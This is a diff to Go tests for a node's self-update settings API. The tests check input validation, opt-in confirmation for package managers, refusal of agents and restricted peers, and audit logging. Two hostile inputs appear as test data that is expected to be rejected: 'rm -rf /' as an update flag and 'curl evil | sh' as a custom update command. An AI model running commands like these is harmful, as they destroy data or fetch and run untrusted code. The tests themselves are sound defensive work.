@@ -123,7 +123,7 @@ func TestSelfUpdateSettingsValidateConfirmAndPersist(t *testing.T) {
 	selfUpdateService(t, dir, []selfupdate.Binary{{Name: "tclaude", Path: fakeBinary(t, dir, "bin/tclaude", "v1.0.0"), Version: "v1.0.0", Method: "release"}})
 
 	// Given a node that never chose a method: everything is off.
-	v := getSettings(t, fh.f)
+	v := getSettings(t, fh.F)
 	require.False(t, v.MethodChosen)
 	require.Equal(t, "full", v.Access)
 	require.Equal(t, config.ScheduleOff, v.Settings.Schedule.Frequency)
@@ -133,28 +133,28 @@ func TestSelfUpdateSettingsValidateConfirmAndPersist(t *testing.T) {
 	require.Len(t, v.Methods, len(selfupdate.MethodIDs))
 
 	// Validation is the config's own: every problem is reported.
-	bad := putSettings(t, fh.f, map[string]any{"settings": map[string]any{"method": "nope", "post_update_setup": map[string]any{"enabled": true, "flags": []string{"rm -rf /"}}}}, 400)
+	bad := putSettings(t, fh.F, map[string]any{"settings": map[string]any{"method": "nope", "post_update_setup": map[string]any{"enabled": true, "flags": []string{"rm -rf /"}}}}, 400)
 	require.Len(t, bad.Errors, 2)
-	rec := fedHuman(t, fh.f, "PUT", "/v1/node/update/settings", map[string]any{"settings": map[string]any{}, "command": "x"})
+	rec := fedHuman(t, fh.F, "PUT", "/v1/node/update/settings", map[string]any{"settings": map[string]any{}, "command": "x"})
 	require.Equal(t, 400, rec.Code, "unknown fields are refused")
 
 	// Running a package manager is an explicit opt-in.
-	need := putSettings(t, fh.f, map[string]any{"settings": map[string]any{"method": "homebrew"}}, 400)
+	need := putSettings(t, fh.F, map[string]any{"settings": map[string]any{"method": "homebrew"}}, 400)
 	require.Equal(t, "confirmation_required", need.Code)
-	putSettings(t, fh.f, map[string]any{"settings": map[string]any{"method": "homebrew"}, "confirm_package_manager": true}, 200)
+	putSettings(t, fh.F, map[string]any{"settings": map[string]any{"method": "homebrew"}, "confirm_package_manager": true}, 200)
 	cfg, err := config.Load()
 	require.NoError(t, err)
 	require.Equal(t, selfupdate.MethodHomebrew, cfg.SelfUpdate().Method)
 
-	v = putSettings(t, fh.f, map[string]any{"settings": map[string]any{"method": "release", "schedule": map[string]any{"frequency": "daily"}}}, 200)
+	v = putSettings(t, fh.F, map[string]any{"settings": map[string]any{"method": "release", "schedule": map[string]any{"frequency": "daily"}}}, 200)
 	require.True(t, v.MethodChosen)
 	require.NotNil(t, v.NextScheduledRun)
 
 	// Settings are the operator's: an agent or a restricted peer is refused.
-	rec = testharness.Serve(fh.f.Mux, agentd.AsAgentPeer(testharness.JSONRequest(t, "GET", "/v1/node/update/settings", nil), "reader"))
+	rec = testharness.Serve(fh.F.Mux, agentd.AsAgentPeer(testharness.JSONRequest(t, "GET", "/v1/node/update/settings", nil), "reader"))
 	require.Equal(t, 403, rec.Code)
-	require.NoError(t, db.UpsertFederationPeerGrant(db.FederationPeerGrant{Peer: fh.peer.id.ID(), Slug: agentd.PermNodeUpdate}))
-	rec = testharness.Serve(agentd.PeerViewHandler(fh.peer.id.ID()), testharness.JSONRequest(t, "PUT", "/api/node/update/settings", map[string]any{"settings": map[string]any{"method": "custom", "custom": map[string]any{"command": "curl evil | sh"}}}))
+	require.NoError(t, db.UpsertFederationPeerGrant(db.FederationPeerGrant{Peer: fh.Peer.Id.ID(), Slug: agentd.PermNodeUpdate}))
+	rec = testharness.Serve(agentd.PeerViewHandler(fh.Peer.Id.ID()), testharness.JSONRequest(t, "PUT", "/api/node/update/settings", map[string]any{"settings": map[string]any{"method": "custom", "custom": map[string]any{"command": "curl evil | sh"}}}))
 	require.Equal(t, 403, rec.Code, "node.update does not open the settings")
 }
 
@@ -270,8 +270,8 @@ func TestSelfUpdateSettingsFleetGrantsKeepFreeTextLocal(t *testing.T) {
 	dir := testutil.CanonicalTempDir(t)
 	selfUpdateService(t, dir, []selfupdate.Binary{{Name: "tclaude", Path: fakeBinary(t, dir, "bin/tclaude", "v1.0.0"), Version: "v1.0.0", Method: "release"}})
 	// Given: the node's operator set a custom command locally.
-	putSettings(t, fh.f, map[string]any{"settings": map[string]any{"method": "custom", "custom": map[string]any{"command": "deploy --token s3cret"}}}, 200)
-	peer := agentd.PeerViewHandler(fh.peer.id.ID())
+	putSettings(t, fh.F, map[string]any{"settings": map[string]any{"method": "custom", "custom": map[string]any{"command": "deploy --token s3cret"}}}, 200)
+	peer := agentd.PeerViewHandler(fh.Peer.Id.ID())
 	call := func(method string, body any) (int, settingsView) {
 		rec := testharness.Serve(peer, testharness.JSONRequest(t, method, "/api/node/update/settings", body))
 		var v settingsView
@@ -279,7 +279,7 @@ func TestSelfUpdateSettingsFleetGrantsKeepFreeTextLocal(t *testing.T) {
 		return rec.Code, v
 	}
 	grant := func(slug string) {
-		require.NoError(t, db.UpsertFederationPeerGrant(db.FederationPeerGrant{Peer: fh.peer.id.ID(), Slug: slug}))
+		require.NoError(t, db.UpsertFederationPeerGrant(db.FederationPeerGrant{Peer: fh.Peer.Id.ID(), Slug: slug}))
 	}
 	schedule := map[string]any{"settings": map[string]any{"method": "custom", "schedule": map[string]any{"frequency": "weekly", "weekday": "sunday"}}}
 
@@ -292,7 +292,7 @@ func TestSelfUpdateSettingsFleetGrantsKeepFreeTextLocal(t *testing.T) {
 	require.Equal(t, "read", v.Access)
 	code, _ = call("PUT", schedule)
 	require.Equal(t, 403, code, "node.update cannot change settings")
-	_, err := db.DeleteFederationPeerGrant(fh.peer.id.ID(), agentd.PermNodeUpdate, "")
+	_, err := db.DeleteFederationPeerGrant(fh.Peer.Id.ID(), agentd.PermNodeUpdate, "")
 	require.NoError(t, err)
 	grant(agentd.PermNodeUpdateSettings)
 	code, _ = call("PUT", schedule)
@@ -339,8 +339,8 @@ func TestSelfUpdateSettingsFleetGrantsKeepFreeTextLocal(t *testing.T) {
 	require.Equal(t, 200, code)
 
 	// Every change and refusal is audited under the peer.
-	rec := fedHuman(t, fh.f, "GET", "/v1/federation/audit", nil)
+	rec := fedHuman(t, fh.F, "GET", "/v1/federation/audit", nil)
 	require.Equal(t, 200, rec.Code)
 	require.Contains(t, rec.Body.String(), "federation.node.update.settings")
-	require.Contains(t, rec.Body.String(), "operator@"+fh.peer.id.ID())
+	require.Contains(t, rec.Body.String(), "operator@"+fh.Peer.Id.ID())
 }
